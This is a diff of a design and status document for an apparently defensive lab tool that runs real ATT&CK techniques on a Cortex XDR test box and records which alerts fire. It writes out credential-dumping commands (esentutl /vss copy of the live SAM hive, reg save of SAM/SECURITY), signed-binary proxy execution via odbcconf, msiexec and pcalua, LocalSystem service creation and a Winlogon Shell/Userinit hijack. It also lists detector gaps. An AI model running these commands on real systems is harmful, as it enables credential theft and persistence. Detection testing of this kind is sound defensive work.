@@ -2,7 +2,7 @@
 
 **Type:** Coordinator / scenario (not a `generate_log` data-source module)
 **Transport:** WinRM to the target box (pywinrm) + LogSim's existing network transports
-**Status:** Phase 4 - 31 stories (30 Python + 1 YAML), 64 builtin payloads and 70 catalogued techniques, validated against a live Cortex-agent box
+**Status:** Phase 4 - 32 stories (31 Python + 1 YAML), 68 builtin payloads and 73 catalogued techniques, validated against a live Cortex-agent box
 
 Unlike every other module, this one does **not** fake telemetry. It triggers *real* [Atomic Red Team](https://github.com/redcanaryco/invoke-atomicredteam) techniques on a *real* Windows workstation running the **Cortex XDR agent** — so XSIAM's agent-bound **endpoint** behavioral analytics genuinely fire — while LogSim emits **synthetic network logs pinned to that same box's real host/user/IP** and timed around the real activity. XSIAM then stitches endpoint + network into one coherent incident. An XSIAM management-API key can flip the agent between alerting and blocking.
 
@@ -373,7 +373,7 @@ Four detector gaps that no earlier story reached, run as the `xdr_cred_proxy` st
 | Payload | Technique | What it does |
 |---|---|---|
 | `sam_hive_dump` *(existing builtin)* | T1003.002 | `reg.exe save` of SAM/SYSTEM/SECURITY, deleted immediately |
-| `esentutl_copy` | T1003.003 | `esentutl /y /vss` copies a database file — the `ntds.dit` code path, run on a scratch `.edb` because this box is not a domain controller |
+| `esentutl_copy` | T1003.003 | `esentutl /y /vss` copies the **live SAM hive** through VSS (the `ntds.dit` analogue on a workstation); if the hive copy is refused it falls back to a scratch `.edb` |
 | `msdt_diag` | T1218 | `msdt.exe -id PCWDiagnostic -skip yes` launches a diagnostic package (signed-binary proxy) |
 | `pcalua_forfiles` | T1202 | `pcalua.exe -a cmd.exe -c …` and `forfiles /c "cmd /c …"` each run a child |
 
@@ -381,7 +381,7 @@ Notes:
 
 - T1003.002 already existed as `sam_hive_dump` in `payloads.py` (`xdr_cred_theft`); Tranche 4 **reuses** it rather than shipping a second `reg save` payload that would trip the same analytic.
 - **MSDT has no dedicated ATT&CK sub-technique** — `T1218.007` is Msiexec, not MSDT. The step maps to the parent `T1218` (System Binary Proxy Execution) to stay accurate.
-- `esentutl /y /vss` succeeds on the scratch file and reports `copied:true` (verified live); on a domain controller the same payload could point at `C:\Windows\NTDS\ntds.dit`.
+- `esentutl /y /vss` now points at `C:\Windows\System32\config\SAM` (the workstation analogue of `ntds.dit`) and reports `copied:true` plus the byte count; on a domain controller the same payload could point at `C:\Windows\NTDS\ntds.dit`. A refused hive copy falls back to a scratch `.edb` and reports `fallback_copied`, so a blocked copy is never silently scored as a detector miss.
 - `forfiles` requires the whole child command (`cmd /c …`) inside its `/c` string; a bare `/c …` is executed as a program name and fails ("The system cannot find the file specified").
 - `msdt` may stay running (a diagnostic UI); the payload waits 8 s, records `exited`, then kills it. No artifacts are left, so its cleanup is a no-op.
 - Box instrumentation applied 2026-11-26 for event-driven attribution: Security log **1 GB**, **Process Creation (4688) success+failure with command line**, and **PowerShell script-block logging** enabled. These are persistent lab settings, not per-run artifacts.
@@ -392,10 +392,39 @@ Notes:
 |---|---|
 | `sam_hive_dump` (T1003.002) | LOW **"Dumping Registry hives with passwords"** (T1003); HIGH **"Uncommon sensitive registry hive dump by reg.exe lolbin process which was executed by rare causality process"** (once each for SAM and SECURITY); HIGH **"Credential Gathering - 238881747"**; HIGH **"SYNC - Credential Gathering - 1082701410"** (twice) |
 | `pcalua_forfiles` (T1202) | MEDIUM **"Indirect command execution using the Program Compatibility Assistant"** (`target = pcalua.exe`); `forfiles` produced no distinct alert |
-| `esentutl_copy` (T1003.003) | **no alert** — the scratch `.edb` copy ran; the analytic may require `ntds.dit`/DC context, so treat T1003.003 as unconfirmed |
+| `esentutl_copy` (T1003.003) | **no alert on the first run** — the scratch `.edb` copy ran. Retargeted at the live SAM hive and re-probed 2026-12-03: `copied:true` (65,536 bytes) and **four HIGH alerts** — "Uncommon filesystem registry SAM hive access by a lolbin actor in a shadow copy folder", "Uncommon creation or access operation of sensitive shadow copy by a high-risk process", and two "Credential Gathering Protection" analytics (T1003.002). The earlier gap was the target file, not the detector. |
 | `msdt_diag` (T1218) | **no alert** — `msdt.exe` launched (PID recorded), no analytic |
 
-The five observed names now lead the T1003.002 `expected_alerts`; T1202 leads with the pcalua analytic. Keep T1003.003/T1218 as documented gaps rather than promising a name.
+The five observed names now lead the T1003.002 `expected_alerts`; T1202 leads with the pcalua analytic; T1003.003 leads with the SAM/shadow-copy names. Keep T1218 (MSDT) as a documented gap rather than promising a name.
+
+### Tranche 5 — service execution, signed-binary proxy, Winlogon persistence (`activities.py`)
+
+Four more detector classes, run as the `xdr_service_proxy` story:
+
+| Payload | Technique | What it does |
+|---|---|---|
+| `sc_service_exec` | T1543.003 | `sc.exe create` a LocalSystem service whose `binPath` runs a batch marker, `sc start`, verify the marker, then `sc stop` / `sc delete` |
+| `odbcconf_regsvr` | T1218.008 | `odbcconf /s /a {REGSVR C:\Windows\System32\scrrun.dll}` invokes `DllRegisterServer` through a signed Microsoft binary |
+| `msiexec_web` | T1218.007 | `msiexec /q /i http://example.com/logsim-<tag>.msi` attempts a remote install (the attempt is the telemetry; the package is not a valid MSI) |
+| `winlogon_shell` | T1547.004 | Points Winlogon `Shell` and `Userinit` at marker commands, reads them back, then restores both values from a saved copy |
+
+Notes:
+
+- `sc create` already existed as `new_service` (used by `xdr_persistence_sweep`), but it only creates. `sc_service_exec` adds **start + marker verification**, which is what produces the service-execution telemetry. It is a separate payload so the older story keeps its create-only semantics.
+- **`odbcconf` must be run with `/s`.** Without it the process opens a modal error dialog and never returns in session 0 — the first live run blocked for 15 minutes until the process was killed. With `/s` it exits in ~2 s. `scrrun.dll` is registered in place (idempotent); registering a copy would repoint the system CLSIDs at a file the cleanup deletes. The payload reports `invoked`, `rc` and `registered` separately, because the analytic keys on the invocation, not on a successful registration.
+- `msiexec /i <http URL>` is deliberately not backed by a real MSI: the URL returns a non-MSI body, msiexec exits with `1619` (package could not be opened), and the remote-install command line is still the detection. Nothing is installed, so cleanup is a no-op.
+- Winlogon `Shell`/`Userinit` are restored **twice**: immediately inside `execute` (the box never stays in the modified state) and again in `cleanup` from a `.prev` JSON file, which also preserves the original value kind (`String` vs `ExpandString`) without expanding `%…%`. If either restore fails the judge says so loudly instead of reporting a clean run.
+
+**Live run, 2026-12-03 (`xdr_service_proxy`).** All five steps OK and cleaned up; the Winlogon values were byte-identical to baseline afterwards:
+
+| Payload | Alert observed |
+|---|---|
+| `sc_service_exec` (T1543.003) | LOW **"LOLBIN process executed with a high integrity level"** (`initiator_cmd = sc.exe start logsim-…-svc`, target `cmd.exe`); LOW **"Multiple alerts of different MITRE tactics were seen"**. No separate "service created" name fired. |
+| `odbcconf_regsvr` (T1218.008) | HIGH **"Uncommon execution of ODBCConf to load dll directly"** and HIGH **"Evasion Technique - 3048798454"** — both fired while the process was still blocked on the dialog, confirming the analytic is command-line driven |
+| `msiexec_web` (T1218.007) | HIGH **"Malicious Installer - 2216858168"** (msiexec exit `1619`) |
+| `winlogon_shell` (T1547.004) | HIGH **"Malicious Registry Operation - 3774858619"** — the analytic names `Userinit` specifically |
+
+All four observed names now lead their catalog rows. The odbcconf payload was re-probed on its own after the `/s` fix (2 s, `invoked:true`, `rc:-10`, `registered:false`) to confirm it no longer stalls.
 
 ### Atomic-test-backed stages (vetted, by test number)
 
@@ -514,6 +543,6 @@ Adding another lab tool is one entry in `EXTRA_TOOLS` (name, on-disk file, URL, 
 ## Roadmap
 
 - **Phase 1 (done):** `connection.py` ✅ → `executor.py` (WinRMAtomic + DryRun) → one reference story → `orchestrator.py`; `/api/v1/attack/*` routes.
-- **Phase 4 (done):** 31 stories, 64 builtin payloads, 70 catalogued techniques. The 25 original advanced activities plus the 22 Tranche 2/3/4 payloads in `activities.py` use only built-in Windows binaries apart from the five Tranche-3 hacktools, which the Kickstarter stages into `C:\ProgramData\LogSim`; the manifest lists every payload like any other builtin.
+- **Phase 4 (done):** 32 stories, 68 builtin payloads, 73 catalogued techniques. The 25 original advanced activities plus the 26 Tranche 2/3/4/5 payloads in `activities.py` use only built-in Windows binaries apart from the five Tranche-3 hacktools, which the Kickstarter stages into `C:\ProgramData\LogSim`; the manifest lists every payload like any other builtin.
 - **Phase 2:** data-driven story files, closed-loop incident pull-back, tighter time alignment, MCP tools, the Kickstarter installer.
 - **Phase 3:** more executors (Caldera, SSH/Kali), multi-host lateral-movement stories — see the design note [Two-Agent Lateral Movement](xdr-two-agent-lateral-design.md) for the seams a real A→B pivot between two differently-named Cortex-agent boxes would need.
